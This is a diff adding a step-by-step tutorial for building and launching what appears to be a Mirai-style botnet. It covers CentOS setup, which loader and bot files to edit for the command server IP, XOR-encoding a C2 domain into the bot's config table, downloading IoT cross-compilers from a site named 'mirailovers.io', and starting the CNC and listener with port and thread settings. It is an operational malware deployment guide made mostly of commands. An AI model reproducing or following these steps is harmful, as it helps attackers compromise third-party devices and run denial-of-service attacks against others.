@@ -1,0 +1,78 @@
+TUT made by @VIET-NAM  VIET-NAM Project
+
+// [1] System Setup & EOL Repo Fix (CentOS 7)
+sed -i 's/mirrorlist/#mirrorlist/g' /etc/yum.repos.d/CentOS-*
+sed -i 's|#baseurl=http://mirror.centos.org|baseurl=http://vault.centos.org|g' /etc/yum.repos.d/CentOS-*
+yum clean all
+yum makecache
+yum update -y
+yum install epel-release -y
+sed -i 's/mirrorlist/#mirrorlist/g' /etc/yum.repos.d/epel.repo
+sed -i 's|#baseurl=http://download.fedoraproject.org/pub/epel|baseurl=https://archives.fedoraproject.org/pub/archive/epel|g' /etc/yum.repos.d/epel.repo
+yum groupinstall "Development Tools" -y
+yum install gmp-devel screen wget bzip2 gcc nano gcc-c++ electric-fence sudo git libc6-dev httpd xinetd tftpd tftp-server mysql mysql-server gcc glibc-static -y
+ln -s /usr/lib64/libgmp.so.3 /usr/lib64/libgmp.so.10 2>/dev/null
+
+// [2] Go Environment (Modern Version 1.22.2)
+cd /tmp
+wget https://go.dev/dl/go1.22.2.linux-amd64.tar.gz
+rm -rf /usr/local/go && tar -C /usr/local -xzf go1.22.2.linux-amd64.tar.gz
+export PATH=$PATH:/usr/local/go/bin
+export GOROOT=/usr/local/go
+export GOPATH=$HOME/Projects/VIET-NAM
+export PATH=$GOPATH/bin:$GOROOT/bin:$PATH
+export GOROOT=/usr/local/go; export GOPATH=$HOME/Projects/VIET-NAM; export PATH=$GOPATH/bin:$GOROOT/bin:$PATH; go get github.com/go-sql-driver/mysql; go get github.com/mattn/go-shellwords
+source ~/.bash_profile
+go version
+go env
+cd ~/
+
+// change ip
+loader/src/main.c
+loader/src/headers/config.h
+dlr/main.c
+bot/util.c
+
+// added domain
+drag file xor.c to ur vps and type command
+gcc xor.c -o xor
+./xor string 230.btc-f2pool.top
+and add TABLE_CNC_DOMAIN in table.c file
+"botnet.yourdomain.com" is your domain, and it is connected to the IP to host the botnet
+
+add_entry(TABLE_CNC_DOMAIN, "\xa2\xaf\xa2\xef\xb3\xa0\xbb\xaf\xa4\xb5\xf3\xf1\xf3\xf0\xef\xac\xad", 17);
+
+number 17 will correspond to xor bytes
+
+mkdir /etc/xcompile
+cd /etc/xcompile
+BASE_URL='https://mirailovers.io/HELL-ARCHIVE/COMPILERS/'
+archs=('armv4l' 'armv5l' 'armv6l' 'armv7l' 'i586' 'm68k' 'mips' 'mipsel' 'powerpc' 'sh4' 'sparc' 'x86_64')
+for arch in "${archs[@]}"; do
+    wget -q --no-check-certificate "${BASE_URL}cross-compiler-${arch}.tar.bz2" -O "${arch}.tar.bz2"
+    tar -jxf "${arch}.tar.bz2" && mv "cross-compiler-${arch}" "${arch}" 2>/dev/null || true
+    rm -f "${arch}.tar.bz2"
+done
+
+// [5] Build & Start
+service httpd restart
+cd ~/cnc/ && bash build.sh
+cd ~/ && bash build.sh
+
+ulimit -n 999999
+cd cnc/
+bash build.sh
+
+cd ~/
+chmod 777 *
+bash build.sh
+
+ulimit -n999999; ulimit -u999999; ulimit -e999999
+
+// How to start cnc and listen
+cd cnc/
+ulimit -n999999; ulimit -u999999; ulimit -e999999
+screen ./cnc 55555 1337 10
+screen ./listen
+
+Help: 12397 is bot port, 1337 is cnc port, 10 is thread (max threads is 750)
